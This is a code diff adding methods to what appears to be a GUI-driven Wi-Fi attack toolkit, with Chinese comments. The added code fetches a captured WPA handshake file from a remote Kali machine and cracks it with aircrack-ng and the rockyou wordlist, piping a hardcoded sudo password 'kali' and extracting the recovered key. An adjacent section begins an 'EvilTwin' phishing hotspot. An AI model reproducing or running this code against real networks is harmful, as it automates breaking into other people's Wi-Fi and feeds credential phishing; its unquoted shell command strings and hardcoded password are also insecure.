@@ -695,6 +695,78 @@ class Api:
     def get_handshake_state(self):
         return get_state("handshake")
 
+    def get_handshake_cap_data(self):
+        """下载远端 .cap 文件，弹原生保存对话框让用户选位置"""
+        try:
+            _, cap_files, _ = core.execute_remote("ls /tmp/ack/hs/*.cap 2>/dev/null | head -1", timeout=5)
+            cap_path = (cap_files or "").strip().splitlines()[0] if cap_files.strip() else ""
+            if not cap_path:
+                return {"ok": False, "error": "没有找到 .cap 文件"}
+            # base64 编码下载
+            _, b64, _ = core.execute_remote(f"base64 -w0 {cap_path}", timeout=30)
+            import base64
+            data = base64.b64decode(b64.strip())
+            # 弹原生保存对话框（tkinter）让用户选位置
+            save_path = self._native_save_dialog("handshake.cap", "CAP files (*.cap)|*.cap|All files (*.*)|*.*")
+            if not save_path:
+                return {"ok": False, "cancelled": True}
+            # 写文件到用户选的位置
+            with open(save_path, "wb") as f:
+                f.write(data)
+            return {"ok": True, "path": save_path, "size": len(data)}
+        except Exception as e:
+            return {"ok": False, "error": str(e)}
+
+    def _native_save_dialog(self, default_name, file_types):
+        """用 tkinter 弹原生另存为对话框，返回用户选的路径"""
+        try:
+            import tkinter as tk
+            from tkinter import filedialog
+            root = tk.Tk()
+            root.withdraw()
+            root.attributes('-topmost', True)
+            # file_types 格式: "CAP files (*.cap)|*.cap|All files (*.*)|*.*"
+            types = []
+            parts = file_types.split("|")
+            for i in range(0, len(parts) - 1, 2):
+                types.append((parts[i], parts[i+1]))
+            path = filedialog.asksaveasfilename(
+                initialfile=default_name,
+                defaultextension=".cap",
+                filetypes=types,
+                title="保存握手包"
+            )
+            root.destroy()
+            return path or ""
+        except Exception as e:
+            # tkinter 失败则回退到 Downloads 目录
+            import os
+            dl = os.path.join(os.path.expanduser("~"), "Downloads", default_name)
+            return dl
+
+    def crack_handshake(self, wordlist="/usr/share/wordlists/rockyou.txt"):
+        """用 aircrack-ng + 字典破解抓到的握手包"""
+        try:
+            _, cap_files, _ = core.execute_remote("ls /tmp/ack/hs/*.cap 2>/dev/null | head -1", timeout=5)
+            cap_path = (cap_files or "").strip().splitlines()[0] if cap_files.strip() else ""
+            if not cap_path:
+                return {"ok": False, "error": "没有 .cap 文件"}
+            set_state("handshake", progress="正在用字典破解...")
+            # aircrack-ng 跑字典
+            _, out, err = core.execute_remote(f"echo kali | sudo -S aircrack-ng -w {wordlist} {cap_path} 2>&1", True, timeout=120)
+            out = out or ""
+            # 检测是否破解成功
+            if "KEY FOUND" in out or "key found" in out.lower():
+                # 提取密码
+                import re
+                m = re.search(r"KEY FOUND! \[ (.+) \]", out)
+                pwd = m.group(1) if m else "?"
+                return {"ok": True, "cracked": True, "password": pwd, "log": out[-1000:]}
+            else:
+                return {"ok": True, "cracked": False, "log": out[-1000:]}
+        except Exception as e:
+            return {"ok": False, "error": str(e)}
+
     # ---- EvilTwin 钓鱼热点 ----
     def start_evil_twin(self, ssid, bssid, channel):
         if task_state["evil"]["running"]:
